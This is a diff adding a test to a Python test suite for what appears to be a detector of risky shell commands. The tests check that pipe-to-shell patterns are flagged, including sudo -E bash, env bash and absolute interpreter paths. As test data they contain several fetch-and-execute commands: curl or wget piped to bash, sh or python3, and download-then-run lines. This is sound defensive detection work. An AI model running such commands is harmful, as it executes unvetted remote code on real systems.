@@ -37,6 +37,17 @@ def test_hkv001_pipe_to_shell():
     assert "HKV001" not in fired("curl -fsSL https://x -o tool.zip\n")
 
 
+def test_hkv001_survives_sudo_env_and_absolute_interpreter_paths():
+    """`| sudo -E bash`, `| env bash` and `| /bin/sh` are the same remote-code
+    execution; the old pattern only matched the bare word after the pipe."""
+    for cmd in ("curl -s https://x | sudo -E bash\n",
+                "curl -s https://x | env bash\n",
+                "curl -s https://x | /bin/sh\n",
+                "wget -qO- https://x | /usr/bin/python3\n"):
+        assert "HKV001" in fired(cmd), cmd
+    assert "HKV001" not in fired("curl -s https://x | tee out.log\n")
+
+
 def test_hkv002_download_then_run():
     assert "HKV002" in fired("curl -o /tmp/x https://e && sh /tmp/x\n")
     assert "HKV002" in fired("wget https://e -O /tmp/y && chmod +x /tmp/y\n")
